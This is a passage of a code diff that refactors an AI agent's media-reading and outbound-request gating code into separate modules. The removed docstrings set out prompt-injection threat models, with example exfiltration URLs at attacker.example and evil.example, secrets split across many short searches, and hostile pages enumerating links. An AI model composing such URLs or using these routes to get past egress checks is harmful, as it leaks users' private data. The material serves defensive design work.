     def _read_file_or_picture(self, path: str, offset: int, limit: int, section: str) -> str:
-        """read_file's body. A picture's bytes decoded as text are what a
-        no-vision model got five times in one replay, before it described a
-        photo it never read and tried `sips` (docs/documents-and-pdf.md,
-        "Pictures"); the same door now returns aish's OCR of it, and a PDF's
-        bytes — the same failure — its read_pdf map and text.
-
-        Decided HERE, when the read runs, and never while the call is being
-        prepared: the file is not opened before the read gate has had its say."""
-        target = files.resolve(path, self.cwd)
-        head = self._head_of(target)
-        lines_asked = [
-            name for name, given in
-            (("offset", offset > 1), ("limit", limit != files.READ_MAX_LINES))
-            if given
-        ]
-        if head.startswith(b"%PDF"):
-            served = self._read_pdf(str(target), "", "", section, resolved=target)
-            if lines_asked:
-                served += (
-                    f"\n\n({' and '.join(lines_asked)} do(es) not apply to a PDF: read "
-                    "it by page with read_pdf(pages=…), or read_file the rendition named "
-                    "above.)"
-                )
-            return served
-        if ocr.picture_format(head) is not None:
-            return self._read_picture(
-                target, ignored=lines_asked + (["section"] if section else [])
-            )
-        return files.read_file(path, self.cwd, offset=offset, limit=limit, section=section)
+        return agent_media.read_file_or_picture(self, path, offset, limit, section)
 
     @staticmethod
     def _head_of(target: Path) -> bytes:
-        """The first bytes of a file — enough to tell what it IS — or b"" when
-        it cannot be opened (the ordinary read then says why)."""
-        try:
-            with target.open("rb") as handle:
-                return handle.read(16)
-        except OSError:
-            return b""
+        return agent_media.head_of(target)
 
     def _picture_at(self, path: str) -> Path | None:
-        """The file at `path` when its BYTES are a picture aish's OCR reads
-        (`ocr.picture_format` — magic bytes, never the extension), else None."""
-        target = files.resolve(path, self.cwd)
-        return target if ocr.picture_format(self._head_of(target)) is not None else None
+        return agent_media.picture_at(self, path)
 
     def _read_picture(self, path: Path, ignored: list[str] | None = None) -> str:
-        """A picture file's words, read by aish's OCR: the map first, then the
-        text — the picture counterpart of `_read_pdf`, through the same
-        rendition store, recognizer and labels."""
-        try:
-            rendition = documents.convert_picture(
-                path, self.documents_dir, self._picture_origin(path)
-            )
-        except documents.DocumentError as exc:
-            # The file's name is sender-chosen for an attachment, and an
-            # ERROR result is passed on without the outside banner.
-            return (
-                f"ERROR: {provenance.disarm_markers(str(exc))}."
-                + documents.NO_SHELL_OCR.format(what="picture")
-            )
-        try:
-            rendition = documents.recognise_scans(
-                rendition, path, [1], should_stop=self._cancel.is_set
-            )
-        except Exception as exc:  # reading a picture's words must never end the task
-            rendition = dataclasses.replace(
-                rendition,
-                unread_reason=f"text recognition failed ({type(exc).__name__}: {exc})",
-            )
-        head = self._head_of(path)
-        try:
-            small_enough = path.stat().st_size <= media.IMAGE_MAX_BYTES
-        except OSError:
-            small_enough = False
-        parts = [
-            documents.picture_summary(
-                rendition,
-                pictures=self._takes_pictures(),
-                showable=media.sniff(head) is not None and small_enough,
-            ),
-            f"Text: {rendition.path}\n(re-reading this picture is free: its words are "
-            "cached by its content.)",
-        ]
-        if ignored:
-            parts.append(
-                f"({', '.join(ignored)} do(es) not apply to a picture: this is all of it.)"
-            )
-        parts.append(documents.pages_text(rendition, [1]))
-        return "\n\n".join(parts)
+        return agent_media.read_picture(self, path, ignored)
 
     def _picture_origin(self, path: Path) -> "provenance.ArtefactSource":
-        """What a picture's rendition IS, recorded beside it (#319): outside
-        content exactly when the picture itself reads as outside content (a
-        mail attachment, a download), so its words cannot come back through
-        the document store as this machine's own."""
-        outside = self._reads_outside_content(str(path))
-        return provenance.ArtefactSource(
-            tool="read_file",
-            outside=outside,
-            what=(
-                "aish's OCR of a picture that came from outside this machine"
-                if outside
-                else "aish's OCR of a picture on this machine"
-            ),
-        )
+        return agent_media.picture_origin(self, path)
 
     def _resolve_pdf(self, source: str) -> tuple[Path, str | None]:
-        """A local PDF path for `source`, fetching it first when it is a URL.
-
-        A fetched PDF lands in aish's own document store rather than a temp
-        file: it is then inside the workspace boundary, so the model can go
-        back to it without a second download and without an approval.
-        """
-        if source.lower().startswith(("http://", "https://")):
-            try:
-                data, content_type = web.fetch_binary(source, PDF_MAX_BYTES)
-            except web.BlockedURLError as exc:
-                return Path(), f"blocked: {exc}. Use a normal public URL."
-            except Exception as exc:
-                return Path(), f"could not fetch that URL ({type(exc).__name__}: {exc})."
-            if len(data) > PDF_MAX_BYTES:
-                return Path(), (
-                    f"that PDF is larger than {PDF_MAX_BYTES // (1024 * 1024)} MB."
-                )
-            if not data.startswith(b"%PDF"):
-                # Same failure show_image guards against: the extension agrees
-                # and the bytes do not. Usually a login wall or a landing page.
-                return Path(), (
-                    f"that URL returned {content_type}, not a PDF — it is probably the "
-                    "page the PDF is linked from. Use read_url on it to find the real "
-                    "file, or say you could not reach the document."
-                )
-            try:
-                self.documents_dir.mkdir(parents=True, exist_ok=True)
-                digest = hashlib.sha256(data).hexdigest()[:16]
-                stem = documents.slug(source.rsplit("/", 1)[-1]) or "download"
-                target = self.documents_dir / f"{digest}-{stem}.pdf"
-                if not target.exists():
-                    target.write_bytes(data)
-            except OSError as exc:
-                return Path(), f"could not save the downloaded PDF ({exc})."
-            # The downloaded PDF is outside content in its own right, and it
-            # lands inside the workspace boundary where read_file reaches it
-            # (#319). Recorded here, at the only place that knows the URL.
-            provenance.record_artefact(
-                target,
-                provenance.ArtefactSource(
-                    tool="read_pdf",
-                    outside=True,
-                    source=source,
-                    what="a PDF aish fetched from the web",
-                ),
-            )
-            return target, None
-
-        path = files.resolved(source, self.cwd)
-        if path is None:
-            return Path(), f"could not resolve {source!r}."
-        if not files.within_roots(self.workspace_roots(), path):
-            return Path(), (
-                f"{path} is outside this session's directories. Ask the user to "
-                "/add-dir its folder."
-            )
-        if not path.is_file():
-            return Path(), f"no such file: {path}"
-        return path, None
+        return agent_media.resolve_pdf(self, source)
 
     def _pdf_origin(self, source: str, path: Path) -> "provenance.ArtefactSource":
-        """What a rendition of this PDF IS, recorded beside the rendition (#319).
+        return agent_media.pdf_origin(self, source, path)
 
-        A PDF the owner has on disk is not outside content; the same PDF fetched
-        from a URL is. That distinction is `_brings_outside_content`'s already —
-        `read_pdf` is a `DUAL_SOURCE_TOOLS` member precisely because its
-        argument may be either — so it is asked rather than re-derived here.
-
-        The `or` is the laundering guard. A fetched PDF is saved INTO the
-        document store, so the model can name it back by its local path; without
-        the second half, that second read would relabel the rendition as this
-        machine's own and take the fence down for the bytes it went up for.
-        """
-        fetched = self._brings_outside_content("read_pdf", {"source": source})
-        outside = fetched or self._reads_outside_content(str(path))
-        return provenance.ArtefactSource(
-            tool="read_pdf",
-            outside=outside,
-            source=source if fetched else "",
-            what=(
-                "aish's text rendition of a PDF that came from outside this machine"
-                if outside
-                else "aish's text rendition of a PDF on this machine"
-            ),
-        )
-
-    def _pdf_search(self, rendition: "documents.Rendition", query: str) -> str:
-        """Matching lines by page. A hit on a scan page is marked as OCR text,
-        and the scan pages whose words are not in the rendition are named on
-        EVERY result — a list of hits over part of a document otherwise reads
-        as a search of all of it."""
-        hits = documents.search(rendition, query)
-        recognised = {p.number for p in rendition.pages if p.ocr == "text"}
-        unread = rendition.unread_scans
-        note = (
-            f" Scan page(s) {documents.page_ranges(list(unread))} were NOT searched — "
-            "their words are not in the text (see the map above)."
-            if unread
-            else ""
-        )
-        if not hits:
-            return f"No line contains {query!r}.{note}"
-        lines = [f"Lines containing {query!r}:"]
-        lines.extend(
-            f"  p{page}{' (OCR page)' if page in recognised else ''}: {text}" for page, text in hits
-        )
-        if note:
-            lines.append(note.strip())
-        return "\n".join(lines)
+    @staticmethod
+    def _pdf_search(rendition: "documents.Rendition", query: str) -> str:
+        return agent_media.pdf_search(rendition, query)
 
     def _pdf_opening(self, rendition: "documents.Rendition") -> str:
-        """As much of the document as fits the backend's real output budget.
-
-        Truncation names the exact next call rather than dead-ending: the
-        rendition is page-addressed on disk, so "there is more" is always
-        actionable (#192's continuation lesson, with the file as the cache).
-        """
-        (head, _tail), _source = self._output_caps()
-        text = rendition.text().strip()
-        if len(text) <= head:
-            return text
-        chunks: list[str] = []
-        used = 0
-        for number in range(1, rendition.total_pages + 1):
-            chunk = documents.pages_text(rendition, [number])
-            if used + len(chunk) > head and chunks:
-                break
-            chunks.append(chunk)
-            used += len(chunk)
-        shown = len(chunks)
-        return "\n\n".join(chunks) + (
-            f"\n\n[aish: pages 1-{shown} of {rendition.total_pages} shown. Read on with "
-            f'read_pdf(source=…, pages="{shown + 1}-{rendition.total_pages}"), or jump '
-            "straight to what you need with search=.]"
-        )
+        return agent_media.pdf_opening(self, rendition)
 
     def _pdf_page_images(
         self, path: Path, rendition: "documents.Rendition", numbers: list[int]
     ) -> tuple[list[str], list[str]]:
-        """(markdown lines, stored paths) for the requested pages that cannot be
-        read as text. This is the escalation the whole design turns on: a page
-        with no text layer is not silence, it is a picture, and aish already has
-        a store and three renderers for pictures. Capped, and the cap is stated
-        — a 50-page scan must not silently become 50 images.
+        return agent_media.pdf_page_images(self, path, rendition, numbers)
 
-        The paths are returned as well as embedded, because a markdown line in
-        a tool result is something the model can only PASTE. Until #215 that
-        was the whole escalation: the page was rasterised, stored, described as
-        readable — and delivered to the model as a file path, which no model
-        can read. It is delivered now (`_deliver_tool_media`), and the second
-        return value is what carries it."""
-        if not self._takes_pictures():
-            # Nothing rasterised is something nothing can deliver: on a model
-            # that takes no pictures this used to store the pages, say they
-            # were "attached to this turn", and then send the note saying they
-            # were not (session-20261017-184727). The map says what it can do.
-            return [], []
-        facts = {page.number: page for page in rendition.pages}
-        wanted = [n for n in numbers if n in facts and facts[n].is_scan]
-        if not wanted:
-            return [], []
-        out: list[str] = []
-        stored_paths: list[str] = []
-        for number in wanted[:PDF_MAX_PAGE_IMAGES]:
-            try:
-                data = documents.page_png(path, number)
-                stored = self._store_picture(
-                    data, f"{rendition.source} p{number}", "read_pdf",
-                    self._reads_outside_content(str(path)),
-                )
-            except (documents.DocumentError, ValueError, OSError) as exc:
-                out.append(f"*(page {number} could not be rendered as an image: {exc})*")
-                continue
-            stored_paths.append(str(stored))
-            out.append(
-                f"Page {number} has no text layer. It is rendered as a picture attached "
-                "to this turn — read it from there, and include this line in your answer "
-                f"if the user should see it too:\n\n![{rendition.source} page {number}]({stored})"
-            )
-        if len(wanted) > PDF_MAX_PAGE_IMAGES:
-            rest = ", ".join(str(n) for n in wanted[PDF_MAX_PAGE_IMAGES:])
-            out.append(
-                f"*(pages {rest} are also scans; ask for them in a smaller pages= "
-                f"range — at most {PDF_MAX_PAGE_IMAGES} page images come back at once.)*"
-            )
-        return out, stored_paths
-
-    def _fetch_image_bytes(self, url: str) -> tuple[bytes, str | None]:
-        """(bytes, None) or (b"", problem). Server-side so the browser never
-        fetches a model-chosen URL — see media.py's module docstring."""
-        try:
-            data, content_type = web.fetch_binary(url, media.IMAGE_MAX_BYTES)
-        except web.BlockedURLError as exc:
-            return b"", f"blocked: {exc}. Use a normal public image URL."
-        except urllib.error.HTTPError as exc:
-            # A 404 here is almost always a GUESSED url — a filename invented
-            # from the headline that matches the site's pattern. The old advice
-            # ("read_url the page again for a working one") described a
-            # capability read_url did not have: it stripped every image URL out
-            # of the page, so re-reading returned text again and the model
-            # guessed a second time. Seven of eight calls failed that way in one
-            # session. read_url now lists the page's declared images, so this
-            # says where they actually come from.
-            return b"", (
-                f"the server answered HTTP {exc.code} for that URL. Do NOT guess "
-                "another image URL — a filename built from the headline will 404 "
-                "the same way. read_url the page and use a URL from its "
-                "'images on this page' list VERBATIM; if there is none, say you "
-                "could not find a usable picture."
-            )
-        except Exception as exc:  # transport, DNS, timeout, TLS — all recoverable
-            return b"", f"could not fetch that URL ({type(exc).__name__}: {exc})."
-        if len(data) > media.IMAGE_MAX_BYTES:
-            return b"", (
-                f"that image is larger than {media.IMAGE_MAX_BYTES // (1024 * 1024)} MB. "
-                "Look for a smaller version."
-            )
-        if media.sniff(data) is None:
-            # The failure this catches: a page, a hotlink block, or a WAF
-            # challenge served under an image URL. The extension agrees; the
-            # bytes do not.
-            return b"", (
-                f"that URL is not an image — the server returned {content_type}, not "
-                "picture data. It is probably the page the image sits on, or a "
-                "hotlink block. Get the direct image file URL and try again."
-            )
-        return data, None
+    @staticmethod
+    def _fetch_image_bytes(url: str) -> tuple[bytes, str | None]:
+        return agent_media.fetch_image_bytes(url)
 
     def _read_local_image(self, source: str) -> tuple[bytes, str | None]:
-        """A path already on this machine, confined to the directories images
-        may be displayed from — storing one we could never serve would just move
-        the silent failure to render time."""
-        path = files.resolved(source, self.cwd)
-        if path is None:
-            return b"", f"could not resolve {source!r}."
-        # Asked BEFORE the boundary, and it is the line that closes #318. The
-        # boundary answers "outside — ask the user to /add-dir its folder",
-        # which is true of an ordinary file and is an instruction to reopen the
-        # hole when the file is an evidence frame: adding the state directory
-        # as a root would make every picture of every page aish has driven
-        # readable again. This one is refused wherever it sits.
-        if self._is_evidence_frame(str(path)):
-            return b"", (
-                f"{path} is a picture aish stored of a page it drove, kept as a "
-                "record for the user. It is not readable as image content and "
-                "there is no folder to add: the user already sees it on the "
-                "step it belongs to. To find out what that page says, read it."
-            )
-        if not files.within_roots(self.workspace_roots(), path):
-            return b"", (
-                f"{path} is outside this session's directories, so it could not be "
-                "displayed even if stored. Ask the user to /add-dir its folder."
-            )
-        if not path.is_file():
-            return b"", f"no such file: {path}"
-        try:
-            data = path.read_bytes()[: media.IMAGE_MAX_BYTES + 1]
-        except OSError as exc:
-            return b"", f"could not read {path} ({exc})."
-        if len(data) > media.IMAGE_MAX_BYTES:
-            return b"", f"{path} is larger than {media.IMAGE_MAX_BYTES // (1024 * 1024)} MB."
-        if media.sniff(data) is None:
-            return b"", f"{path} is not a png/jpg/gif/webp image."
-        return data, None
+        return agent_media.read_local_image(self, source)
 
     def add_system_note(self, text: str, source: str | None = None) -> None:
         """Append a note aish itself wrote as the next turn's context, WITHOUT
@@ -12666,1902 +10404,127 @@ class Agent:
         return self._egress_novel_hosts(name, _fetched_args(name, args)) is not None
 
     def _egress_hosts(self, name: str, args: dict) -> set[str]:
-        """The hosts an outbound call would reach — a LOOKUP, for keying the
-        declared-value ledger and nothing else.
-
-        Deliberately not extracted from `_egress_novel_hosts`, which keeps its
-        own fail-closed early returns: those are VERDICTS ("unparseable, so
-        gate"), and folding a verdict into a lookup is how a reader starts
-        deciding things."""
-        if name == "web_search":
-            return _hosts_in_text(str(args.get("query", "")))
-        url = str(args.get("url") or args.get("source") or "")
-        try:
-            host = (urllib.parse.urlsplit(url).hostname or "").lower()
-        except ValueError:
-            return set()
-        # Same refusal as the verdict path: whitespace in a hostname means this
-        # is not one, and an empty set keys the ledger on "" — never granted, so
-        # the caller fails closed rather than matching the placeholder.
-        if not host or any(char.isspace() for char in host):
-            return set()
-        return {host}
+        return agent_gates.egress_hosts(name, args)
 
     def _egress_novel_hosts(self, name: str, args: dict) -> list[str] | None:
-        """Hosts this call would reach that the owner never introduced, or
-        None when the call needs no gate (an untainted attended turn, a
-        non-egress tool, a plain address, or every host already in provenance).
-        Provenance = hosts from owner-authored text (_owner_hosts) + hosts
-        approved on an earlier egress card (_approved_hosts) — hosts that first
-        appeared in tool results or fetched pages deliberately do NOT qualify,
-        since those are exactly what an injected instruction controls.
-
-        **The question is taint, not who pressed start.** This gate used to
-        return on its first line for every attended session, on the reasoning
-        that a watching owner can see the host for themselves. That argument
-        does not survive contact with either half of reality: the owner has
-        said plainly he will not read a card per action, and the risk here was
-        never the host anyway — it is that the URL may have been composed from
-        text on a page rather than by him. So an attended turn is free until
-        it has READ something from outside, and gated afterwards."""
-        if name not in EGRESS_TOOLS:
-            return None
-        attended = self.origin == "user"
-        # **Taint is an argument about INJECTION, and never was one about HIS
-        # DATA (#343 F2).** An untainted turn is free because nothing outside
-        # the machine has spoken yet, so an address the model composed is one it
-        # composed from him. That is exactly the case where it can carry his
-        # home address: the model has it from memory, from a local file, or from
-        # his own message. So the early return is not taken when the call
-        # carries one of his declared values — value-triggered, so an ordinary
-        # untainted read stays free, and the prose that already promised "at ANY
-        # site" becomes true.
-        # …and it is not taken when the store cannot be READ either. Otherwise
-        # the fail-closed direction held on two of the four paths and leaked on
-        # the other two — an untainted read and a search both asked
-        # `_personal_outbound`, which answers "nothing" precisely because
-        # nothing can be read. Three prose surfaces said this failed closed; two
-        # code paths did.
-        if (
-            attended
-            and not self._tainted
-            and not self._personal_outbound(name, args, self._egress_hosts(name, args))
-            and not secrets.personal_unreadable()
-        ):
-            return None
-        if name in ("read_url", "show_image", "read_pdf", "read_media", "browse"):
-            # `browse` names its opening address in `url`, exactly as read_url
-            # does. Teaching this branch that was the load-bearing half of
-            # #341's second slice: listing `browse` in EGRESS_TOOLS alone would
-            # have dropped it into the `web_search` else-branch below, which
-            # reads a `query` argument browse does not have — no hosts, no
-            # gate, and the tool the card exists for freed by an empty string.
-            url = str(args.get("url") or args.get("source") or "")
-            # show_image, read_pdf and read_media also take a local path, which
-            # leaves the machine not at all — nothing to gate. Anything
-            # http(s)-shaped is an egress.
-            if name in ("show_image", "read_pdf", "read_media") and not url.lower().startswith(
-                ("http://", "https://")
-            ):
-                return None
-            try:
-                host = (urllib.parse.urlsplit(url).hostname or "").lower()
-            except ValueError:
-                host = ""
-            # WHITESPACE IN A HOSTNAME IS NOT A HOSTNAME. `urlsplit` hands back
-            # `the search engine` for `https://the search engine/x`, which is
-            # this file's own placeholder for where a query goes — so a model
-            # composing that string reached the per-task ledger under the
-            # sentinel key and freed address-carrying searches for the rest of
-            # the task. Failed closed the way an unparseable address already is.
-            if not host or any(char.isspace() for char in host):
-                return [url.strip() or "(no url)"]  # unparseable → fail closed
-            hosts = {host}
-        else:  # web_search: the query goes to the SEARCH ENGINE and to nothing
-            # else, so a host it names is at most a signal, never a recipient.
-            hosts = _hosts_in_text(str(args.get("query", "")))
-            # …but it DOES reach the search engine, and his home address in a
-            # search box is his data going out by any reading of his own clause
-            # (#343 F4). A query naming no host would otherwise fall out of the
-            # bottom of this function with an empty list and no gate, in both
-            # origins. The placeholder is a DESTINATION for the card to name,
-            # never a host: `_egress_gate` keeps it out of the vouch store,
-            # which is machine-wide and permanent.
-            if not hosts and (
-                self._personal_outbound(name, args, hosts)
-                or secrets.personal_unreadable()
-            ):
-                return [SEARCH_ENGINE_DESTINATION]
-        known = self._owner_hosts | self._approved_hosts
-        novel = sorted(h for h in hosts if h not in known)
-        if not attended:
-            # A triggered session keeps the strict rule: every novel host,
-            # payload or not, since nobody is going to see the answer either
-            # way. A host already in provenance used to return here with no
-            # payload check AT ALL — laxer, unattended, than the attended path
-            # it exists to be stricter than — so an injected worker could put
-            # anything it liked into an address at a host the owner had once
-            # mentioned. It is asked the same question the attended path asks.
-            if novel:
-                return novel
-            return (sorted(hosts) or None) if self._carries_payload(name, args) else None
-
-        # A tainted ATTENDED turn. Reading an unfamiliar page is what research
-        # IS, so what gets gated is the call that CARRIES something — and that
-        # question is now asked of every host, not only unfamiliar ones.
-        if self._url_was_offered(str(args.get("url") or args.get("source") or "")):
-            # A link a result actually offered, followed rather than composed.
-            # The bound is narrow and worth stating narrowly: a COMPOSED URL
-            # carrying an appended secret cannot match a page-authored link, so
-            # this is no sink for data the page does not already hold. It is
-            # NOT a barrier against an ENUMERATED answer — a hostile page can
-            # write one link per possible value and ask for the matching one —
-            # and that channel is accepted rather than fenced (#294), because
-            # closing it means re-gating plain reads.
-            return None
-        if self._mail_link_url(name, args) in self._approved_mail_links:
-            # The same argument, for a link a MAIL offered — and narrower: the
-            # mail-link card has already shown him this exact address and he
-            # said yes to it. Copied verbatim, it carries nothing the message
-            # did not already hold, so a second card about "the address it
-            # built" asked the same question twice and described a composition
-            # that never happened.
-            return None
-        if not self._carries_payload(name, args):
-            return None
-        if self._searching_a_vouched_site(hosts, name, args):
-            return None
-        # Naming a host is not vouching for unlimited data going to it — he may
-        # have pasted a link somebody sent him — and this test used to be
-        # SKIPPED entirely for a host already in provenance, which made any
-        # host he had ever mentioned an open sink.
-        #
-        # `or None`: a search whose query names NO host has nothing to carry
-        # data to, and an empty list would gate it with no host to put on the
-        # card.
-        return novel or sorted(hosts) or None
+        return agent_gates.egress_novel_hosts(self, name, args)
 
     def _searching_a_vouched_site(self, hosts: set, name: str, args: dict) -> bool:
-        """Is this the ordinary act of searching a site the owner has already
-        vouched for by name, on a card, in this session? (#293)
-
-        **Finding information is the first half of reading it.** A search is a
-        read whichever tool performs it, and the two tools disagreed: the same
-        act drew nothing through `web_search` — where the query goes to the
-        search engine and to nobody else — and a card through `read_url` on a
-        site's own search box, purely because a `?query=` was the mechanism.
-        That is a mechanism word deciding a permission, and the owner said what
-        it cost him: *"we probably don't want to question whether I can search.
-        It's obvious I wanted to search."*
-
-        What made it unanswerable rather than merely noisy is that the hold was
-        keyed to the URL STRING. Every other grant in aish is once per site,
-        per form, per link; this one was once per search term, which never
-        repeats — so the card count grew with how well the research was going,
-        which is the shape that teaches him to tap a card blind. Six fired in
-        one task about the same shop (`session-20260823-201444-431613`).
-
-        **Vouched means he saw a card naming this host and said yes** —
-        `_approved_hosts`, never `_owner_hosts`. That asymmetry is the whole
-        safety of this, and it looks backwards until you see the attack it
-        stops: a host is in `_owner_hosts` merely for appearing in text he
-        typed or PASTED, so an address inside a forwarded email is
-        owner-authored by provenance and attacker-chosen in fact. A mention is
-        not a vouch. The first payload to a merely-mentioned host still asks,
-        exactly as #178 P0-2 decided; what is new is only that his answer now
-        LASTS. It always recorded the grant — `_egress_gate` vouches every host
-        the card named — and the payload branch then ignored it, which is why
-        six identical cards could be approved six times and change nothing.
-
-        No length bound on the query, deliberately. A cap does not close the
-        channel — an injection chunks a secret across many short, ordinary
-        searches and stays under any bound worth having — so its only real
-        effect would be to start nagging again on the faceted-search URLs real
-        shops build. The bound that does work is the destination, and it is
-        already enforced above: an unvouched host still gates, carrying or not.
-
-        What a vouch does NOT cover is an address aimed somewhere else from
-        inside the query — an open redirect, an SSRF forward, credentials in
-        userinfo. Those name a second destination he was never shown, so the
-        card he gave for this host says nothing about them.
-
-        **Nor does it cover one of his own stored secrets (#341).** He said yes
-        to searching a shop, not to handing that shop his password, and no
-        reading of the card he approved covers it. In refusal terms this was
-        already true before the vouch escape existed and it stopped being true
-        quietly: residual (a) accepts an arbitrary QUERY, on the argument that
-        the query reaches only that host's own logs — which is an argument
-        about a search term and not about a credential that works elsewhere.
-        Two things then made it worse rather than merely old. Arm 3 now
-        DETECTS the secret and the gate stayed silent anyway, which is the
-        exact shape of a check whose finding nothing acts on. And the vouch has
-        gone from the agent's lifetime (#341) to the machine's (#295 M3), so
-        residual (a) is now permanent rather than per chat — which makes the
-        one thing it must not cover matter more, not less. So the secret joins
-        the list above."""
-        if not hosts or not self._approved_hosts:
-            return False
-        if not all(h in self._approved_hosts for h in hosts):
-            return False
-        url = str(args.get("url") or args.get("source") or "")
-        if name == "web_search":
-            # The query reaches the search engine and nobody else, so it was
-            # never this branch's business; it is judged in _carries_payload.
-            return False
-        if (
-            secrets.index_unreadable()
-            or secrets.contains(urllib.parse.unquote(url))
-            or secrets.contains(url)
-        ):
-            return False
-        # **Nor one of his DECLARED VALUES (#343), and the reason is #341's
-        # scar exactly.** Arm 3b above DETECTS the value; if this branch then
-        # freed it at a vouched host, the finding would be one nothing acts on
-        # — which is the defect the delivery review caught here for stored
-        # secrets one slice ago, and the vouch is now permanent and seeded, so
-        # vouched is the common case rather than the exception.
-        if self._personal_in_url(url, set(hosts)) or secrets.personal_unreadable():
-            return False
-        return not _forwards_elsewhere(url)
+        return agent_gates.searching_a_vouched_site(self, hosts, name, args)
 
     def _carries_payload(self, name: str, args: dict) -> bool:
-        """Would this outbound call take DATA with it, beyond an address?
-
-        The same question `_payload_finding` answers, asked for a yes or no.
-        One implementation, because a gate that decided on one predicate and
-        described itself with another is how a card came to say "wants to send
-        something" about a Reddit thread."""
         return bool(self._payload_finding(name, args))
 
     def _payload_finding(self, name: str, args: dict) -> str:
-        """WHAT this outbound call would take with it, in the owner's own
-        words — or "" when it would take nothing.
-
-        Exfiltration needs a channel, and on a read there are only two: the
-        query the search engine is handed, or everything in a URL that is not
-        the bare address. A link the page offered aish itself is neither — it
-        was not composed, it was followed, which is the one case that
-        distinguishes ordinary reading from smuggling.
-
-        **It returns the finding rather than a boolean because the card has to
-        state what a line CHECKED (#341, L8).** The surviving card said "wants
-        to send something" wherever it fired — a cause nothing established, on
-        eighteen of the owner's thirty-three web-acting cards in a week, every
-        one of them an ordinary read. A gate that knows only *something* can
-        only say *something*, so the sentence and the decision are computed
-        together and by the same code."""
-        if name in DRIVING_TOOLS:
-            # A form the PAGE composed, carrying values AISH composed — the
-            # driven twin of everything below (#295 M3). Same question, asked
-            # of the other channel.
-            return self._driven_finding(name, args)
-        if name == "web_search":
-            # **A search query NAMES a host; it never reaches one.** The query
-            # is handed to the search engine and to nobody else, so `site:` —
-            # which restricts the index, the opposite of a destination — and a
-            # bare domain, which is just a search term, deliver nothing
-            # anywhere. Carding them put a false sentence on the card ("wants
-            # to send something to fly4free.pl") in front of the most ordinary
-            # research move there is. What is still worth one look is an
-            # address the model COMPOSED with data stapled to it: no real
-            # search has that shape, and the answer costs nothing to give.
-            #
-            # UNCHANGED by #341, in both origins, and deliberately: a search
-            # names a host and never reaches one, so the destination arm below
-            # — which asks where a value is going — has nothing to ask about
-            # here. The corpus that motivated #341 is entirely reads.
-            #
-            # What DID change here (#343 F4): a query carrying one of his
-            # DECLARED values. The search arm's reasoning above is about
-            # addresses and destinations, and it is untouched — this is his own
-            # data reaching the search engine, which is the clause #343 serves,
-            # and it is asked with the search's own sentence rather than a
-            # destination's.
-            if said := self._personal_outbound(
-                name, args, self._egress_hosts(name, args)
-            ):
-                return PERSONAL_IN_A_SEARCH.format(what=_personal_words(said))
-            # **And the fault state, on the SAME branch (#353 F2).** The
-            # fail-closed arm lived only in `_egress_novel_hosts`' `not hosts`
-            # case, so a query that happened to NAME a host skipped it entirely
-            # and this function then found nothing to say — no payload, no card,
-            # in both taints, with the store unreadable. Three prose surfaces
-            # claimed closure on all four paths; the test that pinned it used a
-            # query with no host in it, which is why it passed.
-            #
-            # `_personal_outbound` answers "nothing" precisely BECAUSE nothing
-            # can be read, so the arm has to sit beside it rather than inside
-            # it, exactly as it does on the read paths.
-            if secrets.index_unreadable():
-                return "could not read your stored-secret index"
-            if secrets.contains(str(args.get("query", ""))):
-                return "carries one of your stored secrets"
-            if secrets.personal_unreadable():
-                return PERSONAL_UNREADABLE_IN_A_SEARCH
-            return (
-                SEARCH_CARRIES
-                if any(
-                    _address_carries_payload(addr)
-                    for addr in _addresses_in_text(str(args.get("query", "")))
-                )
-                else ""
-            )
-        url = str(args.get("url") or args.get("source") or "")
-        if self._url_was_offered(url):
-            return ""
-        if self.origin != "user":
-            # A triggered session keeps the whole of the old rule. Nobody sees
-            # the answer, so nothing here is traded for legibility.
-            return UNATTENDED_CARRIES if _address_carries_payload(url) else ""
-        return self._value_finding(url)
+        return agent_gates.payload_finding(self, name, args)
 
     def _value_finding(self, url: str) -> str:
-        """What an ATTENDED turn's composed address actually carries — the
-        sentence the card will say — or "" when it carries nothing (#341).
-
-        **The predicate reads the VALUE, not the shape of the address.** Its
-        predecessor fired on any query, any fragment, a path past sixty
-        characters or a host label past forty, and measured against the owner's
-        own week all five of the distinct real URLs he was carded on returned
-        True: a GitHub blob path, a Reddit thread, an Amazon product page and
-        two Allegro listing searches. The card then asserted "wants to send
-        something" about every one of them, which is a cause no line of code
-        established.
-
-        Six arms, and each of them is a FIXED RULE — nothing here judges
-        whether something "looks like data". A judged classifier freeing an
-        egress is barred outright (epic #295 P3: anything that GRANTS
-        permission is a fixed rule, an external fact, or the owner's own act),
-        so a wrong arm here can only ever draw a card that was not needed.
-
-        1. **Userinfo**, unchanged: credentials inside the address.
-        2. **A nested address** in the query or fragment (`_forwards_elsewhere`,
-           unchanged, including its recorded bare-host residual).
-        3. **One of his stored secrets, verbatim**, anywhere in the decoded URL.
-           A join against his own keychain via the primitive
-           `_command_has_a_secret` already uses — zero false positives on
-           faceted search by construction, since a shop's filter is not his
-           password.
-        4. **An opaque token** (`_opaque_run`).
-        5. **The destination**: any query or fragment at a host with NO
-           provenance. This one is load-bearing and is the reason a pure
-           value-shape predicate was rejected. Without it, an injected page
-           composes `https://attacker.example/lookup?q=<his mail, summarised in
-           plain words>` — low entropy, no nested address, no secret verbatim —
-           and it goes free, silently, attended, to a host nobody named. That
-           is full-bandwidth semantic exfiltration, and it is strictly worse
-           than the enumeration residual #294 accepted. `_searching_a_vouched_site`
-           already records why a length cap cannot close the chunking channel
-           and states that *the bound that does work is the destination*; this
-           arm is what keeps that sentence true now the any-query trigger has
-           gone.
-        6. **`HOST_LABEL_MAX`**, unchanged and in both origins.
-        7. **A long run in the PATH at a host with no provenance**
-           (`_longest_path_run` past `PATH_RUN_MIN`). Arms 4 and 5 between them
-           left a hole and it was the classic one: `PLAIN_PATH_MAX` retired
-           attended, arm 4 wants three character classes, arm 5 reads query and
-           fragment only — so `evil.example/<base32 of the thing>` hit no arm
-           at all, and its author reads it back out of his own access logs.
-           Blind to character classes on purpose, because at somebody else's
-           host the question is whether the path has ROOM to hide something,
-           not whether an encoder made it.
-
-        **Provenance here means VOUCHED-OR-OFFERED, and a mere mention is NOT
-        enough.** `_approved_hosts`, never `_owner_hosts`, and that asymmetry is
-        #293's recorded decision rather than an oversight: a host lands in
-        `_owner_hosts` merely for appearing in text he typed OR PASTED, so an
-        address inside a forwarded email is owner-authored by provenance and
-        attacker-chosen in fact. The offered half is asked before this function
-        is reached, by `_url_was_offered`. With the vouch now machine-wide and
-        permanent (#295 M3), arms 5 and 7 cost one card per host, EVER — and
-        the seeding means 11 of the 18 hosts his own history actually reaches
-        never draw that card at all.
-
-        **What DID narrow, said plainly.** The card narrowed, and so did the
